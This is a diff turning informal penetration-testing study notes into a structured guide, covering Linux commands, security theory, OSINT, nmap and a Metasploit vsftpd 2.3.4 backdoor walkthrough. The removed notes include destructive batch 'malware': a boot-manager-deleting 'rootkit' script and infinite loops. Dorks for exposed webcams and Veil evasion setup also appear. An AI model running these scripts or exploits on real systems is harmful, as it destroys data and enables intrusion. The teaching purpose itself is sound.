@@ -1,746 +1,716 @@
------------------File/directory management------------
-	cp = copy file
-	mv = move or rename
-	rm = remove file / empty directory
-		[] rm filename.exe
-		[] rm *
-		[] rm *.jpg 
-	mkdir = make directory (folder)
-		[]mkdir folder_name
-		[] mkdir "folder name"
-	rm -r lsvely delete
-		[] rm -r test_folder
-	rm -rf (remove forcefully)
-		[] rm -rf directory name
-	
-
--------------------Creator-------------------------
-	touch:
-	[] touch filename.txt
-	[] touch file1.txt file2.txt
-	[] touch test{1..10}.txt
-	echo: 
-	[] echo "hello this is text file" > test.txt
-	nano: 
-	[] nano filename.txt
-		type your message, texts 
-		() ctrl + o  then enter key = save
-		() Ctrl + x = close nano
-	vim:
-	[] vim vimfile.txt
-		[] i = for insert mode
-		[] write your text 
-		[] Esc = exit from insert mode
-		[] :wq = save and quite 
-		[] cat vimfile.txt 
-		
-	cat:
-	[] show text.
-
-
------------------------------------------------
-
-	cp = copy file
-	[] CP filename /home/kali/test
-	
-	gunzip: 
-	[] gunzip xxxxxxxxx.gz	
-	
-	cat: word line count: 
-	cat xxxxxx.txt | wc -lcd
-	
---------------------------------------------------
-
-
-	Theory parts: 
-	
-	- Types of Hacker:
-		1. White hat hacker - Security / Defender 
-		2. Blackhat - Attacker / bad hacker 
-		3. Greyhat -- Both / in-between white and black
-		4. Script kiddies - Unknown / flowing steps from youtube or any sources. 
-		5. State sponsored = One country to another country hacking 
-		6. Suicidal Hacker = Kinds of suicide but they kills other too
-		7. Hacktivist = Voice for good or bad propose  
-		
-	- Teams
-		1. Red Team
-		2. Blue Team
-		3. Purple Team
-		4. White Team
-
---------------------------------------------------------
-Information Security: 
-	
-	- Protecting information and it's resources from unauthorized access , theft, attacks and damage. 
-
-Elements of Information Security: 
----------------------------------------
-
-C - Confidentiality (Encrypted)
-I - Integrity (Hashes) 
-A - Availability (Make available , Backup)
-A - Authentication (Identity)
-A - Authorization (Permission / Privilege)
-Non-Repudiation ( guaranteed) 
-
-------------------------------------------
-
-
-Basic Terminologies: 
-
-
-- Vulnerability: weakness / Flaws around your target.
-- Exploit: Taking advantage of vulnerability   
-- Payload: Data that supports exploit 
-- Asset : Physical (Laptop, Logical (Information/Data)
-- Asset value : You decide you asset  based on your asset value 
-- Attack/Hack : Motivation + Vuln. + Method
-- Hack value : Attacker decide your assets based on their asset value
-- Risk - (Physical) Probability of happening something
-- Threat - Alters the asset value
-- Bot/zombie : C & C system or infected machine 
-- Bot-net : a group of infected computers that are secretly controlled by one attacker
-- Adversary: Attacker or a group who hacked your system. 
-- Trojan : Backdoor access / virus
-- Cleaner/wiper : Tool that erase every data, logs.
-- Daisy Chaining : Hacking computer network step-by-step through other computer . Pc A --> B ---> C ---> D (target)
-- PII : Personal Identifiable information.
-- Doxing : Making  public your identity
-- Zero Day Attack : First time Disclosed vulnerability, attack,  of a particular system , computer.
-----------------------------------------------------------------------------
-
-
-Type of Testing 
-
-	- Blackbox - Unknown target 	
-	- Whitebox - Known / friendly target
-	- Greybox - 50% known / 50% unknown testing. 
-
--------------------------------------------------------------------------
-
-Hacking Methodologies: 
-	
-	- Information Gathering / Recon. Reconnaissance / Footprint
-	- Scanning 
-	- Enumeration
-	- System hacking
-	- Covering The Tracks 
-
-----------------------------------------------------------------------
-
-Classification of Attack: 
-
-	- Passive Attack: Eavesdropping, Sniffing 
-	- Active Attack: D-DOS, XSS, SQL 
-	- Close-In Attack: Social Engineering Attacks, Eavesdropping, Shoulder Surfing. 
-	- Insider Attack: Theft, S.E....
-	- Distribution Attack: Delivering pre-compromised devices.
-
------------------------------------------------------------------------
-Impacts of Hack!!!
-	- Reputational Impact
-	- Operational Impact
-	- Financial Impact
-	- Legal Impact
-
-
-------------------------------------------------------------------------
-
-Footprinting : Collecting information about your target. 
-
-	-Target may: people, Organizations (company, office) 
-
-
-
-
-Organization 			Network 			System 
-
-- Location			- Web(domain,/sub-domain	- OS
-- Contact info			- IP Address			- MAC Address 
-- Physical security		- DNS records services		- Port No. 
-- Background of a org. 		- Network Topology 		- Credentials (passwords)
-- Supply chain 			- Public Email address		- Apps
-- News articles, press release	- 
-- Employee Details 
-
-
-
------Web tools for Recon. ------------------
-
-- https://sitereport.netcraft.com/?url=
-- who is
-- urlscan.io
-- sslhopper.com
-- crt.sh
-- OSINT Framework 
-
-------People Search Engine----------------
-
-- spokeo - US
-- truthfinder - us
-- pipl - us,  uk, aus.
-- intelius
-
-
-----
-
---
-
-
------- Search Engine:-------------------------
-
-	Google, Bing, Yoahoo, DuckDUckgo, Baidu(chaina) Yandex(Russia)
-
-
-Google Dorking: 
-
-
-- inurl: 
-- intitle: 
-- intext: 
-
--allinurl: 
--allintitle
--allintext: 
-- site: 
-
-- filetype: 
-- define: 
-- related: 
-- Link:
-- indexof:
-
----GHDB Google Hacking Database-------
-	intitle:"webcamxp 5" intext: "live stream"
-	intitle:"IP Webcam" inurl:"/greet.html"
-	intitle:"webcam" inurl:login
-	intitle:"WEBCAM 7 " -inurl:/admin.html
-
-
-
--------- Full Forms -----------------
-
-- SSL = Secure Sockets layer
-- TSL = Transport layer security 
-- PING = Packet Internet groper
-- TTL = Time to live 
-- ISP = Internet service provide
-- ICMP = Internet Control Message protocol 
-- CIDR = Classless  inter-domain Routing 
-- OSI =  Open system interconnection
-- TCP = Transmission Control Protocol 
-- UDP = User Datagram Protocol 
-- IP = Internet Protocol 
-- Mac = Media Access Control 
-- NIC = Network interface card 
-- MTU = Maximum Transmission Unit
-- ARP = Address Resolution Protocol (Physical address) 
-
------------------------------------------
-
-IP Configration
-
-   OS       command
-- windows = ipconfig
-- Linux = ifconfig
-
-- ifconfig = Show ip and Mac Address
- 	example of mac = aa:11:22:33:bb:00 (physical address
-	example of IP = 192.168.88.123 (Logical address)
-	
-- ip ad 
-
-- arp-scan IPaddress/24
-
------Web application IP finder-----------
-
-	nslookup eljeenalawati.com.np
-	dig google.com
-	whois google.com
------------------------------------------
-Check tools is install or not: 
-apt list toolname 
-
- apt install toolname 
- apt remove tool_name (Only uninstall but some logs may keeps)
- apt purge Tool_Name (Uninstall and delete)
- 
- Stope running tool = Ctrl + C or type Exit
- 
- ----------------------------------------
-
-==========User add==============
-
-useradd username (test)
-passwd username (test)
-(new password eg: abcd123)
-cat /etc/passwd = list users
-
-Permission change : 
-
-	chmod +x filename.exe (user)
-	chmod +7 filename.exe (User)
-	chmod +777 filename.exe (user, User group, Other users)
-	
-Download file: eg. .jpg, .png, .pdf
-wget paste URL 
-	
------------How to hide your machine from internet----------
------------Be an Anonymous---------------------------------
-
-	- Change mac address
-	- Use VPN (trusted vpn Only)
-	- Use Tor Browser
-
-- apt install macchanger -y
-	macchanger -h
-	macchanger -r eth0
-
-- apt install tor -y or 
-	download from google 
-	Unzip from GUI
-	then lunch directly. 
-----------------------------------------------
-	
-=====Web application Info. Gather============
-
-	theHarvester (overall information about target)
-	Spiderfoot ( -----")
-	subfinder (Sub domain gathering)
-	amass (sub domain gather)
-
-- git clone [paste url]
-
- theHarvester:
- 
-  	COnfiture API:
-  	locate theHarvester
-  	cd /etc/theHarvester
- 
- ------ System hacking steps-------
- Check whether the target is live or not. 
- 	-ping		|
- 	-browser	| Information Gathering 
- 	-traceroute	|
- 	-arp-scan	|
- 	
-Scanning:
-	-nmap target_ipaddress/domain
- 		-findout open ports
- 	
- 	more useful commands: 
- 	0 nmap ip_address -v = Verbosity
- 	1		-p = particular port
- 	2		-sV = Service Version
- 	3		-O = Operating system
- 	4 		-A = Aggressive scan
- 	5. 		-sC = Nmap script
- 	
- 	
- 	
-	- Enumeration
- 
-
-------------------------------------------------- 
-Attacker and target machine on 
-
-ip ad = show your ip address
-
-arp-scan your ip/24
- -(list connected device's ip addr)
- -(Copy your target ip address)
- 
-nmap target IP -sV
-
+# Cybersecurity and Penetration Testing Reference Guide
+
+---
+
+## 1. Linux File and Directory Management
+
+### Core Commands
+* **Copy Files (`cp`):**
+  ```bash
+  cp <source_file> <destination_path>
+  # Example: Copy a file to a specific directory
+  cp filename.txt /home/kali/test/
+  ```
+* **Move or Rename (`mv`):**
+  ```bash
+  mv <old_name> <new_name>
+  mv <file_name> <destination_directory>
+  ```
+* **Remove Files or Directories (`rm`):**
+  ```bash
+  rm filename.exe       # Remove a specific file
+  rm *                  # Remove all files in the current directory
+  rm *.jpg              # Remove all JPEG files
+  rm -r test_folder     # Recursively delete a directory and its contents
+  rm -rf directory_name # Forcefully and recursively delete a directory
+  ```
+* **Make Directory (`mkdir`):**
+  ```bash
+  mkdir folder_name
+  mkdir "folder name"   # Create a directory with spaces in its name
+  ```
+
+### File Creation and Editing
+* **Create Empty Files (`touch`):**
+  ```bash
+  touch filename.txt
+  touch file1.txt file2.txt
+  touch test{1..10}.txt  # Creates test1.txt, test2.txt, ..., test10.txt
+  ```
+* **Write Text to Files (`echo`):**
+  ```bash
+  echo "hello this is text file" > test.txt
+  ```
+* **Nano Editor (`nano`):**
+  ```bash
+  nano filename.txt
+  # Usage:
+  # - Type your text.
+  # - Ctrl + O, then Enter: Save changes (Write Out).
+  # - Ctrl + X: Exit Nano editor.
+  ```
+* **Vim Editor (`vim`):**
+  ```bash
+  vim vimfile.txt
+  # Usage:
+  # - Press 'i' to enter Insert mode.
+  # - Write/modify text.
+  # - Press 'Esc' to exit Insert mode.
+  # - Type ':wq' and press Enter to save and quit.
+  ```
+* **View File Contents (`cat`):**
+  ```bash
+  cat vimfile.txt
+  ```
+* **Archive Extraction (`gunzip`):**
+  ```bash
+  gunzip archive.gz
+  ```
+* **Word, Line, and Character Count (`wc`):**
+  ```bash
+  cat filename.txt | wc -l -w -c
+  # Flags:
+  # -l: Count lines
+  # -w: Count words
+  # -c: Count bytes/characters
+  ```
+
+---
+
+## 2. Theoretical Foundations of Information Security
+
+### Hacker Classifications
+1. **White Hat Hacker:** Security professional, defender, or ethical hacker working with authorization.
+2. **Black Hat Hacker:** Malicious attacker exploiting vulnerabilities for personal gain or damage.
+3. **Grey Hat Hacker:** Acts with mixed intentions; may find vulnerabilities without authorization but discloses them without malicious intent.
+4. **Script Kiddie:** Non-technical individual using pre-existing tools or scripts without understanding how they work under the hood.
+5. **State-Sponsored Hacker:** Advanced Persistent Threats (APTs) backed by nation-states to target foreign infrastructure or steal intelligence.
+6. **Suicide Hacker:** Attackers who compromise highly secure systems without concern for being caught or facing legal consequences.
+7. **Hacktivist:** Attacker motivated by political, social, or religious ideologies.
+
+### Operational Teams (Infosec Color Wheel)
+* **Red Team:** Offensive security team focused on simulating real-world attacks.
+* **Blue Team:** Defensive security team focused on protection, detection, and incident response.
+* **Purple Team:** Collaborative integration of offensive (Red) and defensive (Blue) tactics to optimize security operations.
+* **White Team:** Neutral group that oversees, monitors, and evaluates exercises between the Red and Blue teams.
+
+### Elements of Information Security (CIA Triad and Triad Extensions)
+* **Confidentiality:** Restricting unauthorized access to information (e.g., Encryption).
+* **Integrity:** Ensuring information is not tampered with or modified (e.g., Cryptographic Hashes).
+* **Availability:** Ensuring information and services are reliably accessible to authorized users (e.g., Redundancy, Backups).
+* **Authentication:** Verifying the identity of a user or system (e.g., Multi-Factor Authentication, Identity management).
+* **Authorization:** Granular control over permissions and access privileges to resources.
+* **Non-Repudiation:** Guaranteeing that a transaction or action cannot be denied by the party who performed it (e.g., Digital Signatures).
+
+### Key Cybersecurity Terminologies
+* **Vulnerability:** A flaw or weakness in software, hardware, or organizational procedures that can be exploited.
+* **Exploit:** The method, code, or technique used to take advantage of a vulnerability.
+* **Payload:** The code or data delivered to the target during an exploit to achieve the attacker's objectives.
+* **Asset:** Any physical (e.g., laptop, server) or logical (e.g., proprietary data, customer information) resource worth protecting.
+* **Asset Value:** The monetary or strategic value assigned to an asset.
+* **Attack/Hack Formula:** $\text{Motivation} + \text{Vulnerability} + \text{Method}$
+* **Hack Value:** The perceived worth or prestige of a target asset to an attacker.
+* **Risk:** The probability or likelihood of a threat exploiting a vulnerability and causing negative consequences.
+* **Threat:** Any potential cause of an unwanted incident that may result in harm to a system or organization.
+* **Bot / Zombie:** A compromised system controlled remotely by an external attacker.
+* **Botnet:** A network of compromised systems secretly controlled by a central Command & Control (C2) server.
+* **Adversary:** An individual or group that poses a threat to security.
+* **Trojan:** Malicious software masquerading as legitimate software to provide backdoor access.
+* **Cleaner / Wiper:** Malicious tools designed to erase system data, logs, or evidence of intrusion.
+* **Daisy Chaining:** A multi-step attack sequence where compromised systems are used to hop into and target other internal systems (`PC A -> PC B -> PC C -> PC D`).
+* **PII (Personally Identifiable Information):** Any data that could potentially identify a specific individual (e.g., SSN, phone numbers, addresses).
+* **Doxing:** Publicly releasing private or identifying information about an individual without their consent.
+* **Zero-Day Attack:** An exploit that targets a vulnerability on the same day it becomes known, leaving zero days for defense/patches.
+
+---
+
+## 3. Penetration Testing Methodologies
+
+### Types of Security Assessments
+* **Black-Box Testing:** Zero knowledge of the internal infrastructure or source code of the target. Simulates external adversaries.
+* **White-Box Testing:** Full knowledge of target systems, source code, and network configurations. Simulates interior developers/architects.
+* **Grey-Box Testing:** Partial knowledge of the target (e.g., limited user credentials or network layout). Simulates insiders with restricted access.
+
+### Standard Hacking Phase Sequence
+1. **Information Gathering / Reconnaissance (Footprinting):** Collecting public and private information about the target.
+2. **Scanning:** Identifying live hosts, open ports, and running services on the target network.
+3. **Enumeration:** Deeply inspecting active services to gather system accounts, banner info, and configuration details.
+4. **System Hacking:** Gaining access, escalating privileges, executing payloads, and maintaining access.
+5. **Covering Tracks:** Deleting system logs, active connections, and intrusion artifacts to avoid detection.
+
+### Classification of Attacks
+* **Passive Attack:** Non-disruptive intercept of data in transit (e.g., Eavesdropping, Packet Sniffing).
+* **Active Attack:** Modifying data packets, executing commands, or disrupting service availability (e.g., DDoS, XSS, SQLi).
+* **Close-In Attack:** Executing physical or spatial compromise close to target systems (e.g., Shoulder Surfing, Physical Social Engineering).
+* **Insider Attack:** Exploiting authorized access to steal assets or disrupt services from within the organization (e.g., Rogue employees).
+* **Distribution Attack:** Tampering with hardware or software components before they are delivered to the target consumer.
+
+### High-Level Impacts of Compromise
+* **Reputational Impact:** Loss of customer trust, brand damage, and negative press.
+* **Operational Impact:** Business disruption, downtime of core systems, and productivity loss.
+* **Financial Impact:** Monetary loss, remediation costs, ransom demands, and business loss.
+* **Legal Impact:** Lawsuits, regulatory fines (e.g., GDPR, PCI-DSS), and compliance violations.
+
+---
+
+## 4. Footprinting and Reconnaissance
+
+### Target Profiling Matrix
+
+| Focus Area | Profile Categories | Specific Data Collected |
+|---|---|---|
+| **Organization** | Location, Employee details, Background | Office address, phone numbers, press releases, supply chain, org chart. |
+| **Network** | Web presence, Infrastructure, DNS | Domains, subdomains, IP ranges, DNS records, public email addresses. |
+| **System** | OS, Hardware, Services | Running Operating Systems, open ports, MAC addresses, credentials. |
+
+### Web Tools for Active OSINT
+* [Netcraft Site Report](https://sitereport.netcraft.com/) - Identifies hosting history, web server technologies, and IP details.
+* **Whois Lookup** - Queries registry databases to find domain ownership, registration details, and contact info.
+* [urlscan.io](https://urlscan.io/) - Scans and analyzes URLs to map out requests, scripts, and DOM trees safely.
+* [SSL Hopper](https://www.sslshopper.com/) - Inspects and diagnoses SSL/TLS certificate chains and expiration dates.
+* [crt.sh](https://crt.sh/) - Searches Certificate Transparency logs to discover registered subdomains.
+* [OSINT Framework](https://osintframework.com/) - A comprehensive visual index of open-source intelligence directory resources.
+
+### People Search Engines
+* **Spokeo** (US-focused search engine)
+* **TruthFinder** (US public records aggregator)
+* **Pipl** (Global identity verification database)
+* **Intelius** (Background check and contact identification)
+
+### Google Dorking (Advanced Search Queries)
+Google Dorking utilizes search operators to filter index results for sensitive documents or administrative portals.
+
+#### Core Operators
+* `inurl:<pattern>` - Filters results to URLs containing the specified text.
+* `intitle:<pattern>` - Filters results to pages with the specified text in their title tag.
+* `intext:<pattern>` - Searches only inside the main body text of pages.
+* `site:<domain>` - Restricts search results to a specific domain or TLD (e.g., `site:org`).
+* `filetype:<ext>` - Restricts search results to specific extensions (e.g., `filetype:pdf`, `filetype:xls`).
+* `define:<word>` - Displays the definition of the word.
+* `related:<url>` - Finds websites that are similar to the specified URL.
+* `link:<url>` - Finds pages linking to the specified URL.
+* `indexof:<directory>` - Discovers directory listing pages (e.g., `index of /admin`).
+
+#### Google Hacking Database (GHDB) Practical Examples
+```text
+intitle:"webcamxp 5" intext:"live stream"
+intitle:"IP Webcam" inurl:"/greet.html"
+intitle:"webcam" inurl:login
+intitle:"WEBCAM 7 " -inurl:/admin.html
+```
+
+---
+
+## 5. Networking and Diagnostic Cheat-Sheet
+
+### Acronym Definitions
+* **SSL:** Secure Sockets Layer
+* **TLS:** Transport Layer Security
+* **PING:** Packet Internet Groper
+* **TTL:** Time To Live
+* **ISP:** Internet Service Provider
+* **ICMP:** Internet Control Message Protocol
+* **CIDR:** Classless Inter-Domain Routing
+* **OSI:** Open Systems Interconnection
+* **TCP:** Transmission Control Protocol
+* **UDP:** User Datagram Protocol
+* **IP:** Internet Protocol
+* **MAC:** Media Access Control (Physical Address)
+* **NIC:** Network Interface Card
+* **MTU:** Maximum Transmission Unit
+* **ARP:** Address Resolution Protocol
+
+### Network Configuration Commands
+
+#### Windows Configuration
+```cmd
+ipconfig
+```
+
+#### Linux Configuration and Address Resolution
+```bash
+ifconfig          # Displays legacy interface configurations, IP, and MAC addresses
+ip ad             # Modern utility to show network interfaces and assigned IPs
+arp-scan <subnet>/24  # Scans the local network for live hosts and retrieves MAC addresses
+```
+
+#### Domain and DNS Diagnostics
+```bash
+nslookup eljeenalawati.com.np  # Simple query to resolve Domain names to IP addresses
+dig google.com                 # Deep, formatted DNS zone querying tool
+whois google.com               # Queries registration records
+```
+
+---
+
+## 6. Linux System Administration
+
+### Package Management (`apt`)
+```bash
+apt list --installed                  # Check installed packages
+apt install <package_name>            # Install a package from repository
+apt remove <package_name>             # Uninstall package but preserve configuration files
+apt purge <package_name>              # Completely uninstall package and delete configurations
+```
+* **Process Interruption:** Press `Ctrl + C` to stop a running tool or script, or type `exit` to close the terminal session.
+
+### User Account Administration
+```bash
+useradd test           # Add a new system user named 'test'
+passwd test            # Set or change the password for the user 'test'
+cat /etc/passwd        # Check the system user configuration file
+```
+
+### File Permissions (`chmod`)
+Linux permissions represent access for Owner (User), Group, and Others.
+
+* **Relative Modification:**
+  ```bash
+  chmod +x filename.exe  # Add execution permission for everyone
+  ```
+* **Octal Absolute Permissions:**
+  ```bash
+  chmod 700 filename.exe # Read/Write/Execute for Owner only
+  chmod 755 filename.exe # RWX for Owner; Read and Execute for Group and Others
+  chmod 777 filename.exe # RWX for Owner, Group, and Others (unsecure)
+  ```
+
+### File Downloader (`wget`)
+```bash
+wget http://example.com/file.pdf
+```
+
+---
+
+## 7. Anonymity and Operational Security (OpSec)
+
+To protect identity and maintain operational stealth, use these core methodologies:
+1. **Change MAC Address:** Prevent tracking of hardware interfaces across networks.
+2. **Virtual Private Network (VPN):** Use a verified, non-logging VPN to encrypt egress traffic.
+3. **Tor Network:** Route traffic through the anonymous Tor network.
+
+### MAC Address Spoofing
+```bash
+apt install macchanger -y
+macchanger -h              # Display help
+macchanger -r eth0         # Assign a random MAC address to interface eth0
+```
+
+### Installing and Running Tor Services
+```bash
+apt install tor -y
+# Tor can also be obtained from the Tor Project website. Extract the package and run:
+./start-tor-browser.desktop
+```
+
+---
+
+## 8. Passive and Active Reconnaissance Tools
+
+### Core Subdomain and Information Aggregators
+* **theHarvester:** Gathers emails, subdomains, hosts, employee names, open ports, and banners from public sources.
+* **SpiderFoot:** Highly automated OSINT platform that queries over 100 public data sources.
+* **Subfinder:** Fast passive subdomain discovery tool.
+* **Amass:** Deep network mapping and attack surface discovery tool.
+
+```bash
+git clone https://github.com/laramies/theHarvester.git
+```
+
+#### Configuring theHarvester API Keys
+API files can be customized to query third-party platforms.
+```bash
+locate theHarvester
+cd /etc/theHarvester
+# Edit api-keys.yaml to add target API credentials
+```
+
+---
+
+## 9. System Hacking: Scanning, Exploitation, and Shells
+
+### Service Scanning (`nmap`)
+Perform scanning once target visibility is verified via `ping`, browser tests, `traceroute`, or `arp-scan`.
+
+```bash
+nmap <target_ip_or_domain>
+```
+
+#### Vital Nmap Command Arguments
+* `-v`: Verbosity level (provides real-time feedback during scan execution).
+* `-p <port>`: Scans a specific port or list of ports (e.g., `-p 21,80,443`).
+* `-sV`: Service version detection (probes open ports to determine service name and version).
+* `-O`: Operating System detection.
+* `-A`: Aggressive scan (enables OS detection, service version detection, script scanning, and traceroute).
+* `-sC`: Performs script scanning using default Nmap Scripting Engine (NSE) scripts.
+
+### Vulnerability Exploitation Workflow (Example: vsftpd 2.3.4)
+
+#### 1. Host Identification & Scanning
+```bash
+ip ad                  # View attacker IP address
+arp-scan 192.168.1.0/24 # Find target machine IP on the local subnet
+nmap 192.168.1.50 -sV   # Scan target machine to analyze running services
+```
+*Port scanner findings confirm target has an open FTP service on port 21 running `vsftpd 2.3.4`:*
+```text
 21/tcp   open  ftp         vsftpd 2.3.4
+```
 
--------------------------------------------------------
+#### 2. Metasploit Framework Exploitation
+```bash
+msfconsole
+```
+Within the Metasploit interactive console:
+```msf
+msf6 > search vsftpd
+msf6 > use exploit/unix/ftp/vsftpd_234_backdoor  # Select appropriate exploit module
+msf6 exploit(unix/ftp/vsftpd_234_backdoor) > show options
+msf6 exploit(unix/ftp/vsftpd_234_backdoor) > set RHOSTS 192.168.1.50  # Target IP address
+msf6 exploit(unix/ftp/vsftpd_234_backdoor) > set LHOST 192.168.1.100  # Attacker IP address
+msf6 exploit(unix/ftp/vsftpd_234_backdoor) > exploit
+```
 
- msfconsol
- 
-	--> search vsftpd
-	--> use 1 
-	---> show options
-	--> set RHOSTS [target IP]
-	--> set LHOST [Attacker IP]
-	--> test ---------100% 
-	---> run or exploit
---------------------------------------------------
+#### 3. Interacting with Shells
+```meterpreter
+meterpreter > shell
+# Drops into the standard Linux command line interface
+$ whoami
+root
+$ ls
+$ cd /home/
+```
+* **Session Management:**
+  * To drop from standard system shell back into the Meterpreter context: `exit` or `Ctrl + C`.
+  * To background a Meterpreter session: `background` or `Ctrl + Z`.
+  * To list active sessions within Metasploit: `sessions`
+  * To interact with a backgrounded session: `sessions -i <session_id>`
 
- meterprater >
- 	shell
- 	- whoami = root
- 	
- 	-ls 
- 	- cd /home/
- 	- 
+---
 
+## 10. Attack Mechanics and Security Standards
 
+### Password Attack Taxonomies
+1. **Guessing:** Utilizing known personal attributes of the victim (addresses, names, birthdates).
+2. **Stealing:** Retrieving plain-text passwords through physical theft, shoulder surfing, or device theft.
+3. **Dictionary Attack:** Attempting every word listed in a curated dictionary file.
+4. **Brute-Force Attack:** Systematically testing every possible combination of characters.
+5. **Hybrid Attack:** Combining dictionary words with random characters, numbers, or symbols.
+6. **Rainbow Table Attack:** Matching password hashes against large, pre-calculated databases of plaintext-hash pairs.
 
+### TCP Connection Lifecycle
+During connection establishment and termination, flag combinations indicate packet states.
 
+#### TCP Flags
+* **SYN (Synchronization):** Initiates a connection.
+* **ACK (Acknowledgement):** Confirms receipt of packets.
+* **FIN (Finish):** Closes connection gracefully.
+* **RST (Reset):** Abruptly aborts a connection.
+* **PSH (Push):** Passes data directly to application layer without buffering.
+* **URG (Urgent):** Prioritizes specific packet payloads.
 
+#### Handshake Processes
+* **Three-Way Handshake (Establishment):**
+  $$\text{Client} \xrightarrow{\text{SYN}} \text{Server} \xrightarrow{\text{SYN-ACK}} \text{Client} \xrightarrow{\text{ACK}} \text{Server}$$
+* **Four-Way Handshake (Termination):**
+  $$\text{Client} \xrightarrow{\text{FIN}} \text{Server} \xrightarrow{\text{ACK}} \text{Server} \xrightarrow{\text{FIN}} \text{Client} \xrightarrow{\text{ACK}} \text{Server}$$
 
-!!! if (meterpreter >) ------> root (shell)
-	(root) ----> meterpreter (Ctrl+c) 
+### Vulnerability Standardization Frameworks
+* **CVE (Common Vulnerabilities and Exposures):** An industry-wide registry tracking unique, publicly known software vulnerabilities.
+* **CVSS (Common Vulnerability Scoring System):** A standardized system used to evaluate and score the severity of a vulnerability.
 
+#### CVSS Severity Classifications
+* **Low:** 0.1 – 3.9
+* **Medium:** 4.0 – 6.9
+* **High:** 7.0 – 8.9
+* **Critical:** 9.0 – 10.0
 
----------------------------------------------------
+---
 
-Password Attack: 
+## 11. Social Engineering and Malware Analysis
 
-	1) Guessing (Address, Releatives, Numbers, Equeipement)
-	2) Stealing (Stealing from devices, Shoulder surfing)
-	3) Dictionary (like Users: Arun, Barun, Carun, Pass word)
-	4) Burte-Force (Hit and trail)
-	5) Hybrid (Random)
-	6) Rainbow Table(Hases) (Decrypt, Encrypt)
-	-
---------------------------------------------------------
---
-TCP Connection: 
+### Social Engineering Frameworks
+Social Engineering is the psychological manipulation of human behavior to gain unauthorized access or confidential information.
 
-	SYN - Synchronization  (3 Way handshake process)
-	ACK - Acknowledgement  ((3 Way handshake process)
-	FIN - Finish (4 Way handshake process)
-	RST - Reset
-	PSH - Push
-	URG - Urg
+#### Vectors of Social Engineering
+1. **Physical:** On-site execution (e.g., tailgating, building entry).
+2. **Phone:** Voice-based manipulation (Vishing).
+3. **Computer:** Software or email-based exploitation (Phishing).
 
--------------------------------------------------------
+#### Social Engineering Classifications
+* **Honeytrap:** Luring targets using romantic or social attraction.
+* **Tailgating:** Following authorized personnel into restricted physically secured areas.
+* **Phishing:** Sending deceptive emails that mimic trusted sources to steal credentials or execute malware.
+* **Vishing:** Deceptive telephone calls using voice impersonation.
+* **Smishing:** text-message (SMS) based phishing schemes.
 
-	CVE = Common Vulnerablities and Exposures
-		
-		- Vulnerablities, bugs, exploits
-	
---------------------------------------------------------
-	
-	CVSS = Comman Vulnerablities scoring system
-	
-		- scoring system (harm ful or normal (
-			- 0.1 - 3.9 = Low
-			- 4.0 - 6.9 = Medium 
-			- 7.0 - 8.9 = High
-			- 9.0 - 10.0 = Critical Vulnerablity 
-			
---------------------------------------------------------
+### Malware Taxonomy
+* **Ransomware:** Encrypts storage systems and demands payment in exchange for decryption keys.
+* **Virus:** Malicious code that attaches itself to legitimate executables and replicates when executed on a single host.
+* **Worm:** Standalone malicious program that self-replicates across networks without human intervention.
+* **Trojan:** Delivery mechanism that hides malicious payloads under the guise of useful tools.
+* **Logic Bomb:** Payloads configured to execute automatically when specific logical conditions or timestamps are met.
+* **Keylogger:** Hardware or software utility that logs keystrokes to steal credentials.
+* **Spyware:** Monitors and harvests web browser history, keystrokes, or active applications.
+* **Cleaner / Wiper:** Systematically overwrites logs and user files to disrupt operations or hide tracks.
+* **Wrapper / Encoder:** Obfuscation utilities wrapping malicious files in standard files to bypass antivirus engines.
+* **Adware:** Automatically displays advertisements to monetize or redirect browser sessions to malicious nodes.
+* **Rootkit:** Concealed malware that installs deep within the OS kernel to hide files, network connections, and system processes.
 
+#### Virus Classifications
+* **Macro Virus:** Written in macro languages to infect office suites (e.g., MS Word, Excel).
+* **Multipartite Virus:** Attempts to infect both the boot sector and system files simultaneously.
+* **File Extension Virus:** Targets and appends malicious code to specific file formats (e.g., `.txt`, `.bmp`).
+* **Polymorphic Virus:** Modifies its signature and decryptor routine each time it infects to evade signature-based detection.
+* **Metamorphic Virus:** Rewrites its entire codebase from scratch with each replication while preserving functional logic.
 
-=====Social Engineering=========================
+---
 
-	Social Engineering (Psychological manipulation of human or technique of convensing) 
-	
-	
-	- Ways of Soc.Eng. 
-		1. Physical 
-		2. By Phone 
-		3. Computer
-		
-	- Types of S.E attacks: 
-	
-		1. Honeytrap 
-		2. Tailgating 
-		3. Phishing
-		4. Vishing
-		5. Smishing 
-		
-		
------ Malware: -------------------
+## 12. Payload Crafting and Evasion Tools
 
-	- Malicious softwares: 
-		
-		- Ransomeware 
-		- Virus (Vital Information Resorces under siege) (Affacts Single computer )
-		- Worm (It can infects multiple computers)
-		- Trojan (it gave us Reverse tcp, meterpreter access )
-		- Logic Bomb (Kinds of automatomation )
-		- Key-Logger (It records key stroke)
-		- Spywares (Capturing any browser's history)
-		- Cleaner / wipers (Logs delete, or deletes all data)
-		- Wrapper/Encoders (Security bypass technique, wrapping with extra fake layer)
-		- Adware (Bad ads, technique to redict toward infected link)
-		- Rootkits (Damage to the OS, Windows file management)
-		
-		
-	- Types of Virus:  = (Vital Information Resorces under siege)
-		
-		- Macro Virus (To infect any MS Office products like word, Excel,etc)
-		- Multipartite Virus (Boot records delet, load)
-		- File Extension virus (extension siege eg, .txt, .bmp)
-		- Polymorphic Virus (
-		- Metamorphic Virus (
-		
-		
-====Simple malware writing================
-		
-		
-		
-		start notepad
-		start mspaint
-		start cmd
-		start calculator
-		
-		
-	- (Save as .bat)
-	
-	
-	@echo off 
-	:dir 
-	md %random%
-	goto loop
-	
-	
-	assoc.abc=hack
-	ftype hack=notepad.exe
-	
-	
-	rootkits :
-	@echo off
-	cd\
-	c:
-	attrib -h -r -s bootmgr
-	del bootmanager
+### Basic Batch Script Payload Examples
 
-	shutdown /s /t 0
-	
----------------------------------------
- 
- 	loop: 
- 	
- 		:test
-		start notepad
-		start mspaint
-		start cmd
-		start calculator	
-		goto test	
-		
-		
-- (Save as .bat)
-		
-		
-		
-		
-		
-		
-		
-		
-		
-	Tools: 
-	
-		1. msfvenom 
-		2. msfconsole
-		3. Veil-Framework
-		4. TheFatRat
-		5. Empire
-		
----------------------------------------------------------------------------	
-================Install: Veil=================
-		
-		git clone https://github.com/Veil-Framework/Veil.git
-		cd Veil/
-		./config/setup.sh --force --silent
-		
-		sudo apt update --fix-missing
-		
-		sudo apt update
-		sudo apt install wine -y
-		Wine first time setup
-		winecfg
+#### Pop-up Inundation Loop
+```batch
+@echo off
+:test
+start notepad
+start mspaint
+start cmd
+start calculator
+goto test
+```
 
-		👉 यसले:
